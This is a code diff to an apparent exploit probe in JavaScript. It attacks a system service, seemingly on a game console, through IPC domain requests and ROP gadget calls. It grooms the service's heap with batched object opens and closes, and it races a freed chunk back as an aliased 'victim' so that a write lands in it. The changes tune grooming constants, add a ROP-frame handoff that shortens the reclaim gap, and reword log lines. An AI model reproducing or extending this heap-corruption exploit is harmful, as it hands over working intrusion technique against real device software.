@@ -3,42 +3,19 @@
  * floor aim.
  *
  * Phase 1 of llm/HEAP-SOLVER-PLAN.md. It runs the whole construction from
- * llm/HANDOFF-PLACEMENT.md (steps 0 to 6), then the solver wave: release, commit, a descending
- * sweep of drainer renames, two guard renames and the trigger, with the aim fixed at 0x340.
- * The sweep exists because the class-42 free list's f cannot be read over IPC: the wave drains
- * it with the largest mix it may need, then steps f down to zero, and the readback is the
- * verdict. Every attempt uses the only aim that cannot cross the array for any run size.
+ * llm/HANDOFF-PLACEMENT.md, then the solver wave: release, commit, a descending sweep of
+ * drainer renames, two guard renames and the trigger, with the aim fixed at 0x340. The sweep
+ * exists because the class-42 free list's f cannot be read over IPC: the wave drains it with
+ * the largest mix it may need, then steps f down to zero, and the readback is the verdict.
+ * Every attempt uses the only aim that cannot cross the array for any run size.
  *
- * What the log must show, in order:
+ * Every step log names its action, so a run's order reads straight off the log. Two readings
+ * move between boots: the lake's remainder above the keep, and the settle's cadence for the
+ * boundary passes; the rest is byte-exact once the entry reads 0x3A15C0.
  *
- *   0 recount       free=0x3A15C0    the boot state, stable after a reboot
- *   0b drain        lights to front the span class's arena, emptied at the entry
- *   1 conditioning  lights-only       forty lights (was 8+8: the storages cost 2.5 s of
- *                                    serialized opens for the same ~32 span chunks)
- *   2 groups        -0x17250         8 groups of 59 class-13 objects, eight frames at once
- *   2b parking      -0xAFE0          11 class-2 pages
- *   3 hole held     -0xF420          1953 class-2 objects, then released
- *   4 hold          plan-dependent   the probe caps the hold to keep 283 pages:
- *                                    341 objects here, -0x25AE60, not the fork's -0x64000
- *   5 synchronizer  -0x20            one chunk, no page
- *   5c page filled  -0xFE0           127 children in the permanent's page
- *   5d page release release=~0xCFB0   the block, the fine burst and the parking go together
- *   6 phase mix    lights to front  the boot's residual only, the 6r term excluded
- *   6f victim fill  lights to front  the front carves the released run's head:
- *                                    its chunk 0 at P+0x1000 is the victim's array
- *   6r span release back=~0x1AFE0  between the crossing and the victim's open
- *   7 wave          sweep f=6..0               a class-42 page carved in the window
- *   7 trigger       reply=0x2eec02
- *   7 readback      aliased          the header landed at 0x1400000
- *
- * Steps 1 and 4 are the two deltas that move between boots: step 1 follows the measured
- * per-object costs, step 4 follows the keep-pages the plan computes from the entry free. The
- * others are byte-exact once the entry reads 0x3A15C0.
- *
- * The wave's sweep line carries the attempt's f, the drainer and guard parking, the readback
- * and the action. A `readback=aliased` is the hit. The dose lines are diagnostics: they show
- * whether the guards carved a fresh class-42 page, but the readback is the verdict, and a miss
- * at 0x340 is a short write, which is safe. A cross is impossible by construction
+ * A `readback=aliased` is the hit. The dose lines around the sweep are diagnostics -- they say
+ * whether the guards carved a fresh class-42 page -- but the readback is the verdict, and a
+ * miss at 0x340 is a short write, which is safe. A cross is impossible by construction
  * (llm/SOLVER-GUIDELINES.md, ALLOC-19).
  *
  * The trigger fires on the payload's poll of the launch bytes -- once every drainer and guard
@@ -58,6 +35,14 @@
 import coreRuntime from "../src/core/runtime.mjs";
 import {nulWrites} from "../src/core/helpers/wave.mjs";
 import {decideSweepAction, DRAIN_MAX_F, planDrainComposition} from "./probe-solver-f.mjs";
+/*
+ * `log` comes from the live global lookup on purpose: the visuals patch reassigns
+ * `globalThis.log` at run time, and a destructured import from the core API map would hold
+ * the pre-patch function forever -- tools/bundle.mjs documents the same trap for the relay
+ * wrap. Every probe line therefore flows through whatever `globalThis.log` is right now.
+ */
+import {log} from "../src/core/logger.mjs";
+import {installLoaderLogPatch} from "../src/core/visuals.mjs";
 
 const {
     allocPage,
@@ -116,9 +101,9 @@ const {
     waitRawThread,
     write16,
     write64,
+    writeDomainRequestHeader,
     writeStr,
-    writeXDesc,
-    log
+    writeXDesc
 } = coreRuntime;
 
 const PACKET_BYTES = 0x2000;
@@ -282,6 +267,11 @@ const TARGET_BYTES_ESTIMATE = 0x1B30;
  * bottom at 418 and the 15:03 boot crossed nothing; each 0x1C60 of floor buys one more light
  * of coverage. The service's freeze floor (0x67000) caps how far this can go, and a
  * crossing that lands at this floor still leaves the wave about one attempt of base.
+ *
+ * 0x72000 tried on 2026-12-10 and reverted: the window's instrumented reads then stopped at
+ * its own budget (201 lights, every serve cached) with no front, exactly as at 0x7E000, so the
+ * three lights the move bought changed nothing. The free class-51 population sits above the
+ * reach either way -- the budget was never the binding term, and the ladder keeps its margin.
  */
 const WAVE_FREE_FLOOR_BYTES = 0x78000;
 /*
@@ -290,10 +280,28 @@ const WAVE_FREE_FLOOR_BYTES = 0x78000;
  */
 const LIGHT_BYTES_ESTIMATE = 0x1C48;
 const COARSE_BATCH_LIGHTS = 64;
+/*
+ * The post-close landing watch. The closes answer with no CMIF body, and their free lands
+ * deferred: measured at 500 ms, worth the full cost of the closed lights. The signal is the
+ * pass's own starting free -- after the closes return everything, the counter is back where the
+ * pass found it -- so the watch polls for that instead of sleeping a fixed time. Two seconds at
+ * 200 ms bounds it; the jitter is the counter's own 0xC0.
+ */
+const CLOSE_LANDING_POLL_MS = 200;
+const CLOSE_LANDING_POLLS = 10;
+const COUNTER_JITTER_BYTES = 0xC0;
+/*
+ * The wait floor, on top of the landing poll. The counter returns in ~400 ms (landed=poll 2 on
+ * every pass), but the class settles later: with the poll alone the window crossed one run in
+ * five, while the fixed three seconds it replaced crossed three in five. So the poll stays as
+ * the diagnostic -- it says when the bytes are back -- and the floor stays as the wait, because
+ * what the next pass needs is not the counter's return.
+ */
+const CLOSE_SETTLE_FLOOR_MS = 3000;
 const LIGHT_TEMPLATE_STRIDE = 0x80;
 const COARSE_TAIL_BYTES = 0x20000;
 /*
- * The late drain's floors, at step 6 where the wave will actually see the state. The fine
+ * The late drain's floors, at the mix, where the wave will actually see the state. The fine
  * phase stops above the wave's free floor plus the victim and the pin the recycle will
  * spend (~0x6000), so a boundary it finds leaves the wave's gate satisfied. The coarse
  * phase leaves the fine a 0x20000 tail. The fine's own cap is the floor: a fixed count
@@ -411,7 +419,20 @@ const EARLY_ENTRY_DRAIN_FLOOR_BYTES = 0x94000;
  * trough-shot.
  */
 const EARLY_DEEP_RETRIES = 3;
-const EARLY_DEEP_RETRY_EAT_MS = 3000;
+/*
+ * The storm window, off. Ten windows of three unfrozen seconds (four runs, 2026-12-10,
+ * `logs/20261210-1115*` and `-1116*`) moved the counter by 0xC0 in total -- the counter's own
+ * jitter, zero chunks. The idle menu does not eat, which is what the storm probe measured
+ * across 204 s of freeze, and it kills the "the catch-up ate the landed stock" reading: the
+ * 12:07 crossing at 159 was not the game's appetite. What the retry keeps is its close/reopen
+ * cycle, which is what moves the crossing at all.
+ *
+ * Open: three seconds of game time with a net-zero counter can still CHURN (alloc and free
+ * inside the window), and churn reshuffles the slab lists the front lands in. Cycle-1 crossings
+ * read 2/5 with the window against 0/4 without, so the window may buy ordering rather than
+ * space. Set it back above zero to test that; the counter line beside it says what it cost.
+ */
+const EARLY_DEEP_RETRY_EAT_MS = 0;
 /*
  * The poll's bound: the recycled budget lands in the FS's batch pass, so the retry waits
  * on the counter, not on a blind timer (the lights=0 re-drains of logs 174801/174853 fired
@@ -429,15 +450,19 @@ const EARLY_DEEP_RETRY_POLL_STEP_MS = 500;
  * under the pause (it then measures our own transients, which is also the pause's proof).
  */
 /*
- * The freeze, at arrival: the storm that kills the late mix is the game's own frees -- the
- * cancel's unwind still returning chunks to the span class's free list while the pipeline
- * runs (measured >= 198 chunks across four boots, ALLOC-38). Freezing before the entry drain
+ * The freeze, at arrival: the live game used to hand chunks back to the span class's free
+ * list while the pipeline ran (>= 198 chunks across four boots, ALLOC-38 -- a cancel-unwind
+ * story that predates the no-cancel protocol, ALLOC-44). Freezing before the entry drain
  * stops both directions: the drain measures the arrival depth frozen, the arena stays exactly
- * as empty as the drain leaves it, and the mix crosses against silence. The hang gamble is
- * accepted -- four occurrences, cause unknown, gates ruled out; a dead run costs a reboot,
- * a live one reaches the sweep.
+ * as empty as the drain leaves it, and the mix crosses against silence. The hang gamble was
+ * accepted under this regime -- four occurrences, cause unknown, gates ruled out; a dead run
+ * costs a reboot, a live one reaches the sweep.
+ *
+ * Currently OFF: the unfrozen series and the frozen one read the same refusals on 2026-12-10,
+ * and the frozen regime costs the hang gamble for nothing measurable, so the comparison closes
+ * with the pause off and the pipeline runs against the live menu.
  */
-const PAUSE_GAME_THREADS = true;
+const PAUSE_GAME_THREADS = false;
 /*
  * The freeze lead, zeroed: the 1.5 s version bought the drain ~110 lights (139-157 against
  * 249) but handed the mix the resistant thread caught mid-unwind -- its frees kept landing
@@ -527,10 +552,16 @@ const DOMAIN_RESULT = 0x28;
 const DOMAIN_OBJECT = 0x30;
 
 export async function run() {
-    note("==============================");
-    note("Solver probe: construction and one shot at the floor aim");
-    note("==============================");
-    note("Scope: one descending sweep per boot; the copy writes 0x13 bytes into the array on a hit.");
+    /* The visual patch, the same line the main payload runs: one styled log surface on the
+     * console screen instead of the loader's own overflow, and a log that returns a display
+     * frame so an awaited big-stage line paints before the pipeline continues. Production
+     * clears the screen only in bench mode; this probe keeps the same default. */
+    installLoaderLogPatch();
+
+    await log("==============================");
+    await log("Solver probe: construction and one shot at the floor aim");
+    await log("==============================");
+    await log("Scope: one descending sweep per boot; the copy writes 0x13 bytes into the array on a hit.");
 
     const tracker = beginAllocationTracking();
 
@@ -710,11 +741,15 @@ export async function run() {
 }
 
 /*
- * Fire and forget. `log` belongs to the loader and writes through the game's own console, so
- * awaiting it yields the JS thread to the game loop: milliseconds, in a window measured in
- * hundreds of microseconds. One awaited line between the commit going in flight and the
- * guards being released was enough to push the release past the end of a 14 ms commit and
- * make the guards serialise. Diagnostics therefore never wait.
+ * Fire and forget: the diagnostics never wait for their frame. `log` yields the JS thread to
+ * the game loop, so an awaited line costs one display frame at the best of times and whole
+ * seconds inside a starved catch-up (STATE-33, log 191055: the awaited drain summary became
+ * a 6.5 s yield while the deep boot's storm ran). The wave's own window is the hard rule --
+ * one awaited line between the commit going in flight and the guards' release pushed the
+ * release past a 14 ms commit and made the guards serialise -- and the retry dance keeps it.
+ * The big-stage lines (the step summaries and the phase verdicts) DO wait: one rendered
+ * frame each, between phases, under the quiet freeze, so the operator watches the pipeline
+ * progress line by line.
  */
 function note(text) {
     const pending = log(text);
@@ -815,6 +850,23 @@ function classifyTargetCost(delta, expected) {
     return "between";
 }
 
+/* The serve verdict in words: what the open's counter delta says about the chunk it took. */
+function describeServeCost(cost) {
+    if (cost === "front") {
+        return "carved a fresh page";
+    }
+
+    if (cost === "between") {
+        return "more than a chunk, less than a page";
+    }
+
+    if (cost === "cached") {
+        return "came from the cache";
+    }
+
+    return "the counter was unreadable";
+}
+
 /*
  * The late phase mix, as an instrument: open lights one at a time, each delta sampled and
  * classified, and stop at the first one that charges pages ("front") -- the span class's
@@ -824,20 +876,27 @@ function classifyTargetCost(delta, expected) {
  * floor: the service freezes below its working room (measured 2026-12-08).
  */
 /*
- * One batch's domain-open request templates: sixty-four light opens on the arena root, one
- * per 0x80 slot, the same grid the commit's write table uses. The inner wire is the
- * two-level domain form: the domain header at +0x10, the inner SFCI magic at +0x20, the
- * command at +0x28.
+ * One domain-open request template at `slot`: the outer domain header at +0x10 carries the
+ * root object, the inner SFCI magic sits at +0x20 and the command at +0x28. `command` is the
+ * only word the callers vary: 2 for a light, 200 for the victim, 400 for a class-2 object.
+ */
+function buildDomainOpenTemplate(slot, root, command) {
+    prepPacket(slot, 4, 12, [
+        [16, 1], [18, 0x10], [20, root],
+        [32, CMIF_MAGIC], [40, command]
+    ]);
+    write16(slot + 0x12n, 16n);
+}
+
+/*
+ * One batch's light templates: sixty-four opens on the arena root, one per 0x80 slot, the same
+ * grid the commit's write table uses. Sixty-four is the frame's own limit, not a round number:
+ * every light costs four steps and buildRawFrame holds one result slot per step, 256 of them,
+ * before the table area takes over at 0x1000.
  */
 function buildLightTemplates(base, root) {
     for (let index = 0; index < COARSE_BATCH_LIGHTS; index++) {
-        const slot = base + BigInt(index * LIGHT_TEMPLATE_STRIDE);
-
-        prepPacket(slot, 4, 12, [
-            [16, 1], [18, 0x10], [20, root],
-            [32, CMIF_MAGIC], [40, LIGHT_CMD]
-        ]);
-        write16(slot + 0x12n, 16n);
+        buildDomainOpenTemplate(base + BigInt(index * LIGHT_TEMPLATE_STRIDE), root, LIGHT_CMD);
     }
 }
 
@@ -1271,7 +1330,7 @@ async function openReservationGroupsNative(readerSession, pktBuf, count, order, 
  * confirms it one light at a time. The phase stops at the tail it leaves for the fine phase,
  * at a failed slot, or at the boundary's signature.
  */
-async function coarseDrainLights(arena, readerSession, packet, scheduling, fineFloorBytes, label = "0c") {
+async function coarseDrainLights(arena, readerSession, packet, scheduling, fineFloorBytes, label = "Draining the residual stock") {
     const entries = [];
     const working = allocPage(PACKET_BYTES);
     const templates = allocPage(PACKET_BYTES);
@@ -1279,7 +1338,7 @@ async function coarseDrainLights(arena, readerSession, packet, scheduling, fineF
     const waitBuf = allocPage(0x100);
 
     if (!working || !templates || !results || !waitBuf) {
-        note("PIPELINE: the coarse drain could not allocate its buffers");
+        note("Draining the residual stock: could not allocate the buffers");
         return {entries, front: false};
     }
 
@@ -1288,7 +1347,7 @@ async function coarseDrainLights(arena, readerSession, packet, scheduling, fineF
     /*
      * The coarse's stop leaves the fine phase its tail: a batch only runs when the whole
      * batch plus the tail fits above the fine's floor, so the fine hunt never starts under
-     * the floor. The budget that reaches step 6 is ~1.07 MiB (the grooming's real cost is
+     * the floor. The budget that reaches the mix is ~1.07 MiB (the grooming's real cost is
      * ~2.65 MiB, the hold is most of it), so at this budget the coarse phase is one batch
      * at best. The first restructured boot lost the phase to a silent decline: the break
      * was correct, the silence was not, so the decline now says so.
@@ -1319,7 +1378,7 @@ async function coarseDrainLights(arena, readerSession, packet, scheduling, fineF
         const joined = Number(waitRawThread(launched.handle, 2000000000n, waitBuf)) >>> 0;
 
         if (joined !== 0) {
-            note(label + " batch " + batch + ": the frame did not join, rc=" + hex(joined));
+            note(label + ": batch " + batch + " did not join, rc=" + hex(joined));
             break;
         }
 
@@ -1335,7 +1394,7 @@ async function coarseDrainLights(arena, readerSession, packet, scheduling, fineF
                 entries.push({session: arena.session, object: reply.object});
                 opened++;
             } else if (logged < 3) {
-                note(label + " slot " + index + " failed: result=0x" + reply.result.toString(16));
+                note(label + ": slot " + index + " failed, result=0x" + reply.result.toString(16));
                 logged++;
             }
         }
@@ -1343,18 +1402,18 @@ async function coarseDrainLights(arena, readerSession, packet, scheduling, fineF
         const after = sampleFree(readerSession, packet);
         const delta = before.ok && after.ok ? before.free - after.free : null;
 
-        note(label + " batch " + batch + ": opened=" + opened + "/" + COARSE_BATCH_LIGHTS +
+        note(label + ": batch " + batch + " opened=" + opened + "/" + COARSE_BATCH_LIGHTS +
             " free=" + (after.ok ? hex(after.free) : "read-error") +
             " delta=" + (delta === null ? "?" : hex(delta)));
 
         if (opened < COARSE_BATCH_LIGHTS) {
-            note(label + " batch " + batch + ": a slot failed, the coarse phase stops here");
+            note(label + ": batch " + batch + " failed a slot, the coarse phase stops here");
             break;
         }
 
         if (delta !== null &&
             delta >= COARSE_BATCH_LIGHTS * LIGHT_BYTES_ESTIMATE + 0x4000) {
-            note(label + " batch " + batch + ": pages charged inside the batch, the boundary is " +
+            note(label + ": batch " + batch + " charged pages inside itself, the boundary is " +
                 "crossed, the fine phase takes the confirmation");
             front = true;
             break;
@@ -1380,7 +1439,7 @@ async function batchOpenLights(arena, count, scheduling) {
     const waitBuf = allocPage(0x100);
 
     if (!working || !templates || !results || !waitBuf) {
-        note("PIPELINE: the batch could not allocate its buffers");
+        note("Batching the hold's lights: could not allocate the buffers");
         return entries;
     }
 
@@ -1398,7 +1457,7 @@ async function batchOpenLights(arena, count, scheduling) {
         const joined = Number(waitRawThread(launched.handle, 2000000000n, waitBuf)) >>> 0;
 
         if (joined !== 0) {
-            note("batch: the frame did not join at opened=" + opened + ", rc=" + hex(joined));
+            note("Batching the hold's lights: the frame did not join at opened=" + opened + ", rc=" + hex(joined));
             break;
         }
 
@@ -1411,7 +1470,7 @@ async function batchOpenLights(arena, count, scheduling) {
 
             if (!reply.ok) {
                 if (logged < 3) {
-                    note("batch: slot " + index + " failed at opened=" + opened +
+                    note("Batching the hold's lights: slot " + index + " failed at opened=" + opened +
                         " result=0x" + reply.result.toString(16));
                     logged++;
                 }
@@ -1434,13 +1493,22 @@ async function batchOpenLights(arena, count, scheduling) {
 
 function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxLights) {
     const entries = [];
+    const counts = {cached: 0, between: 0, unknown: 0};
     let boundary = null;
+    let startFree = null;
+    let lastFree = null;
+    let stoppedAtFloor = false;
 
     while (!boundary && entries.length < maxLights) {
         const before = sampleFree(readerSession, packet);
 
+        if (startFree === null && before.ok) {
+            startFree = before.free;
+        }
+
         if (before.ok && before.free - LIGHT_BYTES_ESTIMATE < floorBytes) {
-            note("PIPELINE: " + label + " mix stopped at the free floor, free=" +
+            stoppedAtFloor = true;
+            note(label + ": stopping at the free floor, free=" +
                 hex(before.free) + " floor=" + hex(floorBytes));
             break;
         }
@@ -1448,7 +1516,7 @@ function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxL
         const opened = openDomainCommand(arena.session, arena.root, LIGHT_CMD, packet);
 
         if (!opened.ok) {
-            note("PIPELINE: " + label + " mix " + entries.length + " failed result=" +
+            note(label + ": open " + entries.length + " FAILED, result=" +
                 hex(opened.result) + " transport=" + hex(opened.transport));
             break;
         }
@@ -1457,14 +1525,26 @@ function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxL
         const delta = before.ok && after.ok ? before.free - after.free : null;
         const cost = classifyTargetCost(delta, LIGHT_BYTES_ESTIMATE);
 
+        if (after.ok) {
+            lastFree = after.free;
+        }
+
+        if (cost === "cached") {
+            counts.cached++;
+        } else if (cost === "between") {
+            counts.between++;
+        } else if (cost !== "front") {
+            counts.unknown++;
+        }
+
         /*
          * Only the interesting serves get a line: a cached serve is the common case (the
          * stock's bulk, hundreds per run) and drowns the front and the between readings the
          * placement actually turns on. The counts still reach the step summaries.
          */
         if (cost !== "cached") {
-            note(label + " mix " + entries.length + ": delta=" +
-                (delta === null ? "?" : signedHex(delta)) + " " + cost);
+            note(label + ": open " + entries.length + " delta=" +
+                (delta === null ? "?" : signedHex(delta)) + " -- " + describeServeCost(cost));
         }
 
         const light = {session: arena.session, object: opened.object};
@@ -1475,6 +1555,23 @@ function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxL
             entries.push(light);
         }
     }
+
+    /*
+     * The window's own reading, in the same shape for every run: where it started, how many
+     * serves of each kind it paid, where the front came (or that it did not), and where it
+     * ended. A cached serve costs one light's worth of counter, so `cached` is the free-chunk
+     * population the window faced -- the number the placement turns on, and the one no counter
+     * exposes. Read it across runs to see whether the window is bimodal (a threshold to cross)
+     * or continuous (a variable nobody measures).
+     */
+    note(label + ": window start=" + (startFree === null ? "?" : hex(startFree)) +
+        " lights=" + (entries.length + (boundary ? 1 : 0)) +
+        " cached=" + counts.cached +
+        " between=" + counts.between +
+        (counts.unknown > 0 ? " unknown=" + counts.unknown : "") +
+        (boundary ? " front@" + entries.length : " no-front") +
+        (stoppedAtFloor ? " floor" : "") +
+        " end=" + (lastFree === null ? "?" : hex(lastFree)));
 
     /*
      * The anchor: one more light, opened the instant the boundary is found, while the
@@ -1494,7 +1591,7 @@ function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxL
 
         if (opened.ok) {
             anchor = {session: arena.session, object: opened.object};
-            note(label + " anchor: opened, the boundary's slab survives its close");
+            note(label + ": the anchor is open, the boundary's slab survives its close");
         } else {
             note("PIPELINE: " + label + " anchor failed result=" + hex(opened.result) +
                 " transport=" + hex(opened.transport));
@@ -1502,7 +1599,7 @@ function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxL
         }
     }
 
-    return {entries, boundary, anchor};
+    return {entries, boundary, anchor, startFree};
 }
 
 /*
@@ -1568,6 +1665,114 @@ function probeSpanInventory(label, readerSession, packet, arena, cap) {
     return lights.length;
 }
 
+/*
+ * The victim handoff's steps: the boundary's close (first take only), then the open that takes
+ * its chunk back. Both sends carry the arena's handle, so the two requests leave the raw thread
+ * back to back and no payload round trip sits between them -- that gap is where the faucet's
+ * deposit lands on the freed head. The close's transport is the frame's own step result; only
+ * the open's reply needs a capture.
+ */
+function victimHandoffSteps(working, closeTemplate, openTemplate, results, closeFirst) {
+    const steps = [];
+    const sends = [];
+
+    if (closeFirst) {
+        steps.push({fn: GADGET_MEMCPY,
+            args: [working, closeTemplate, BigInt(LIGHT_TEMPLATE_STRIDE), 0n]});
+        sends.push(steps.length);
+        steps.push(waveSend(working));
+    }
+
+    steps.push({fn: GADGET_MEMCPY,
+        args: [working, openTemplate, BigInt(LIGHT_TEMPLATE_STRIDE), 0n]});
+    sends.push(steps.length);
+    steps.push(waveSend(working));
+    steps.push({fn: GADGET_MEMCPY,
+        args: [results, working + BigInt(DOMAIN_OBJECT), 8n, 0n]});
+    steps.push({fn: GADGET_MEMCPY,
+        args: [results + 8n, working + BigInt(DOMAIN_RESULT), 8n, 0n]});
+
+    return {steps, sends};
+}
+
+/*
+ * The handoff needs the borrowed scheduling and five pages; any missing piece sends the caller
+ * back to the JS close+open.
+ */
+function handoffBuffersReady(scheduling, buffers) {
+    return Boolean(scheduling) && buffers.every(Boolean);
+}
+
+/*
+ * Both handoff workers, built before the close so their pages and memsets stay out of the gap
+ * they exist to shorten. Returns null when the scheduling walk fails or a page does not
+ * allocate, and nameVictim then falls back to the JS close+open.
+ */
+function makeVictimHandoffWorkers(arena, boundaryObjectId, command) {
+    const scheduling = borrowThreadScheduling();
+    const closeTemplate = allocPage(LIGHT_TEMPLATE_STRIDE);
+    const openTemplate = allocPage(LIGHT_TEMPLATE_STRIDE);
+    const working = allocPage(PACKET_BYTES);
+    const results = allocPage(0x20);
+    const waitBuf = allocPage(0x100);
+    const buffers = [closeTemplate, openTemplate, working, results, waitBuf];
+
+    if (!handoffBuffersReady(scheduling, buffers)) {
+        return null;
+    }
+
+    writeDomainRequestHeader(closeTemplate, boundaryObjectId);
+    buildDomainOpenTemplate(openTemplate, arena.root, command);
+    call_rop(GADGET_MEMSET, results, 0n, 0x20n);
+
+    const closeOpen = victimHandoffSteps(working, closeTemplate, openTemplate, results, true);
+    const openOnly = victimHandoffSteps(working, closeTemplate, openTemplate, results, false);
+
+    return {
+        closeOpen: makeWaveWorker(closeOpen.steps, closeOpen.sends, waveScheduling(scheduling, 0)),
+        openOnly: makeWaveWorker(openOnly.steps, openOnly.sends, waveScheduling(scheduling, 0)),
+        results,
+        waitBuf
+    };
+}
+
+/*
+ * One take in the frame: launch, join, then read the open's reply and the close's transport.
+ * A frame that never joined reports a failure without reading the results page, so a take can
+ * never mistake a stale id for a recycled chunk.
+ *
+ * The step indices are the frame's own: close+open is MCPY, SEND(close), MCPY, SEND(open),
+ * MCPY, MCPY, and open-only drops the first two. Reading index 0 would read a MEMCPY's return
+ * (a destination pointer), which is how this log printed a bogus transport once.
+ */
+function takeVictimInFrame(handoff, closeFirst, arena) {
+    const worker = closeFirst ? handoff.closeOpen : handoff.openOnly;
+    const openIndex = closeFirst ? 3 : 1;
+    const closeIndex = 1;
+    const launched = launchWaveWorker(worker, arena.session);
+    const joined = Number(waitRawThread(launched.handle, 2000000000n, handoff.waitBuf)) >>> 0;
+
+    if (joined !== 0) {
+        note("Taking the victim back: the handoff frame did not join, rc=" + hex(joined));
+        return {ok: false, object: 0, result: 0xFFFFFFFF, transport: 0};
+    }
+
+    closeRawThread(launched.handle);
+
+    const reply = parseLightResult(handoff.results, 0);
+    const transport = Number(readFrameResult(worker.frame, openIndex)) >>> 0;
+
+    if (closeFirst) {
+        const closeTransport = Number(readFrameResult(worker.frame, closeIndex)) >>> 0;
+
+        if (closeTransport !== 0) {
+            note("Taking the victim back: the boundary's close answered transport=" + hex(closeTransport));
+        }
+    }
+
+    return {ok: reply.ok, object: reply.object, result: reply.result, transport};
+}
+
 async function nameVictim(readerSession, packet, arena, boundaryLight) {
     /*
      * The dust cover: the fill's transients land on the head only once, and this pause makes
@@ -1576,7 +1781,14 @@ async function nameVictim(readerSession, packet, arena, boundaryLight) {
      */
     await waitMs(VICTIM_HANDOFF_SETTLE_MS);
 
-    closeDomainObjectNow(boundaryLight.session, boundaryLight.object, packet);
+    /* Built before the close: the frames' pages and memsets must not land in the gap they exist
+     * to shorten. A null handoff means the scheduling walk failed, and the JS close+open below
+     * keeps the old behaviour. */
+    const handoff = makeVictimHandoffWorkers(arena, boundaryLight.object, HEAVY_CMD);
+
+    if (!handoff) {
+        closeDomainObjectNow(boundaryLight.session, boundaryLight.object, packet);
+    }
 
     /* The take loop: each open reads the head's top, and the reading's band is the verdict.
      * A take outside the clean band caught the faucet's deposit -- it landed on top of
@@ -1589,10 +1801,18 @@ async function nameVictim(readerSession, packet, arena, boundaryLight) {
 
     for (let take = 1; take <= VICTIM_TAKE_ATTEMPTS; take++) {
         const before = sampleFree(readerSession, packet);
-        const opened = openDomainCommand(arena.session, arena.root, HEAVY_CMD, packet);
+        let opened;
+
+        /* The close does not move the arena's free counter, so sampling before the frame reads
+         * the same baseline the JS path took between the close and the open. */
+        if (handoff) {
+            opened = takeVictimInFrame(handoff, take === 1, arena);
+        } else {
+            opened = openDomainCommand(arena.session, arena.root, HEAVY_CMD, packet);
+        }
 
         if (!opened.ok) {
-            note("PIPELINE: victim open failed result=" + hex(opened.result) +
+            note("Taking the victim back: the open failed, result=" + hex(opened.result) +
                 " transport=" + hex(opened.transport));
             return {ok: false, entry: null, delta: null};
         }
@@ -1600,7 +1820,7 @@ async function nameVictim(readerSession, packet, arena, boundaryLight) {
         const after = sampleFree(readerSession, packet);
         const takeDelta = before.ok && after.ok ? after.free - before.free : null;
 
-        note("6 victim take " + take + ": delta=" +
+        note("Taking the victim back: take " + take + " delta=" +
             (takeDelta === null ? "?" : signedHex(takeDelta)) +
             " recycled=" + (takeDelta !== null && takeDelta > 0 && takeDelta < 0x2000 ? "yes" : "check"));
 
@@ -1873,6 +2093,108 @@ function closeChildren(session, objects, packet) {
  * domain table state of a cycle visible to the next one, which no earlier run
  * ever measured.
  */
+/*
+ * Close a pass's lights and watch the counter until their free has landed.
+ *
+ * `targetFree` is the free the pass found before it opened its lights: once the closes have
+ * returned everything, the counter is back there. The watch polls for it rather than sleeping a
+ * fixed time, because the deferral is what the next pass has to wait out -- and measuring it
+ * costs a counter read instead of a guess.
+ *
+ * The verdict line also carries whether the reply had a CMIF body at all: a domain dispose
+ * answers with a bare stub, so `no-sfco` on every close is the protocol's normal shape, not a
+ * failure.
+ */
+async function closePassAndMeasure(lights, packet, readerSession, label, targetFree) {
+    if (lights.length === 0) {
+        return;
+    }
+
+    const before = sampleFree(readerSession, packet);
+    let failures = 0;
+    let accepted = 0;
+    let refused = 0;
+    let noSfco = 0;
+    let firstRefusal = 0;
+
+    for (const light of lights) {
+        const transport = Number(closeDomainObjectNow(light.session, light.object, packet)) >>> 0;
+
+        if (transport !== 0) {
+            failures++;
+            continue;
+        }
+
+        const magic = Number(read32(packet + 0x20n)) >>> 0;
+
+        if (magic !== 0x4F434653) {
+            noSfco++;
+            continue;
+        }
+
+        const result = Number(read32(packet + 0x28n)) >>> 0;
+
+        if (result === 0) {
+            accepted++;
+        } else {
+            refused++;
+
+            if (firstRefusal === 0) {
+                firstRefusal = result;
+            }
+        }
+    }
+
+    const expected = lights.length * LIGHT_BYTES_ESTIMATE;
+    const target = targetFree === null || targetFree === undefined ? null : targetFree;
+    let landedAt = -1;
+    let lastFree = null;
+    let polls = 0;
+    let settleMs = 0;
+
+    for (; polls < CLOSE_LANDING_POLLS; polls++) {
+        await waitMs(CLOSE_LANDING_POLL_MS);
+        settleMs += CLOSE_LANDING_POLL_MS;
+
+        const sample = sampleFree(readerSession, packet);
+
+        if (!sample.ok) {
+            break;
+        }
+
+        lastFree = sample.free;
+
+        if (target !== null && lastFree + COUNTER_JITTER_BYTES >= target) {
+            landedAt = polls + 1;
+            break;
+        }
+    }
+
+    if (settleMs < CLOSE_SETTLE_FLOOR_MS) {
+        await waitMs(CLOSE_SETTLE_FLOOR_MS - settleMs);
+        settleMs = CLOSE_SETTLE_FLOOR_MS;
+    }
+
+    const returned = before.ok && lastFree !== null ? lastFree - before.free : null;
+    const toTarget = target !== null && lastFree !== null ? lastFree - target : null;
+    let verdict = "chunks only";
+
+    if (returned !== null && returned >= expected + 0x3000) {
+        verdict = "PAGES RETURNED";
+    }
+
+    note(label + ": closed " + lights.length + " lights, failed=" + failures +
+        " accepted=" + accepted + " refused=" + refused +
+        (noSfco > 0 ? " no-sfco=" + noSfco : "") +
+        (refused > 0 ? " first=0x" + firstRefusal.toString(16) : "") +
+        " returned=" + (returned === null ? "?" : signedHex(returned)) +
+        " expected=" + hex(expected) +
+        " target=" + (target === null ? "?" : hex(target)) +
+        " toTarget=" + (toTarget === null ? "?" : signedHex(toTarget)) +
+        " landed=" + (landedAt > 0 ? "poll " + landedAt + "/" + polls : "no (" + polls + " polls)") +
+        " settle=" + settleMs + "ms -- " + verdict);
+}
+
 function createArena(packet) {
     const session = openFspSession();
 
@@ -1928,7 +2250,7 @@ function describeStep(label, before, after, remark) {
     const delta = before.ok && after.ok ? after.free - before.free : null;
 
     return label +
-        " free=" + (after.ok ? hex(after.free) : "read-error") +
+        ": free=" + (after.ok ? hex(after.free) : "read-error") +
         " delta=" + (delta === null ? "?" : hex(delta)) +
         (remark ? " " + remark : "");
 }
@@ -1964,10 +2286,10 @@ function signedHex(value) {
     return hex(value);
 }
 
-// ----- Placement wave (step 7) -----
+// ----- Placement wave -----
 
 /*
